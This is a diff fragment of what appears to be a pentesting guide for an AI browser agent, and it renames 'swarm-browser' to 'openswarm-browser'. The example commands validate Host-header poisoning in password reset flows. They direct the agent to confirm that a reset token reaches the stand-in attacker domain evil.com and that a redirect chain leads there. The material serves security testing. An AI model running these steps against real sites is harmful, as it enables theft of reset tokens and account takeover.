@@ -191,13 +191,13 @@ Before confirming exploitability, use the browser to validate in a real browser 
 
 ```bash
 # Simulate victim clicking password reset link from poisoned Host header
-swarm-browser "Navigate to the password reset URL from the email (containing evil.com) and verify the browser sends the reset token to the attacker domain"
+openswarm-browser "Navigate to the password reset URL from the email (containing evil.com) and verify the browser sends the reset token to the attacker domain"
 
 # Verify redirect chain manipulation via browser navigation
-swarm-browser "Go to https://target.com/forgot-password with Host: evil.com and follow the redirect chain in browser to confirm the Location header sends the user to evil.com"
+openswarm-browser "Go to https://target.com/forgot-password with Host: evil.com and follow the redirect chain in browser to confirm the Location header sends the user to evil.com"
 
 # Direct extraction (no API key needed)
-swarm-browser extract <url> "<js_expression>"
+openswarm-browser extract <url> "<js_expression>"
 ```
 
 Use direct `navigate`/`extract` commands when no AI agent is needed. Use the AI Agent (requires API key) for autonomous multi-step validation.
